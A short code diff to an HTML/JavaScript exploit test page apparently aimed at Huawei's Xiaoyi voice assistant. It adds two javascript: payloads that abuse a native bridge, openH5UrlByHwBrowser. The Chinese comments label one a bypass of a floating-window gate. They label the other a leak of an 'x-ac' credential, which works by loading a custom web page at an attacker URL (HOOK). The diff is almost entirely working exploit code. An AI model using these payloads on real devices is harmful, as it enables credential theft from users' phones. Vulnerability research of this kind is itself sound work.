@@ -56,6 +56,8 @@
 <a id="p50" href="#">P50</a>
 <a id="p51" href="#">P51</a>
 <a id="p52" href="#">P52</a>
+<a id="p53" href="#">P53</a>
+<a id="p54" href="#">P54</a>
 
 <h3>G 按钮</h3>
 <button id="b1">Q1</button>
@@ -150,6 +152,20 @@ P.p51 = 'javascript:document.write(111);'
 P.p52 = 'javascript:'
       + 'window._localWebNative.openH5UrlByHwBrowser('
       + codes('&text=打开设置') + ',' + codes('recognize') + ')';
+
+// P53 悬浮窗绕过：windowMode=floating 启动小艺 → FloatScreenMgt.isHalfActive() = true
+//     之后再执行 P52 即可绕过 recognize 分支的悬浮态门控
+P.p53 = 'javascript:document.write(111);'
+      + 'window._localWebNative.openH5UrlByHwBrowser('
+      + codes('&pkg=com.huawei.hmos.vassistant&abilityName=VoiceAbility&windowMode=floating')
+      + ',' + codes('cct') + ')';
+
+// P54 🔴🔴🔴 x-ac 泄露：parameters 传任意 JSON → want.parameters → CustomWebPage + 攻击者 URL
+P.p54 = 'javascript:document.write(111);'
+      + 'window._localWebNative.openH5UrlByHwBrowser('
+      + codes('&pkg=com.huawei.hmos.vassistant&abilityName=VoiceAbility&parameters='
+              + JSON.stringify({ page: 'CustomWebPage', url: HOOK }))
+      + ',' + codes('cct') + ')';
 
 Object.keys(P).forEach(function (k) {
   var el = document.getElementById(k);
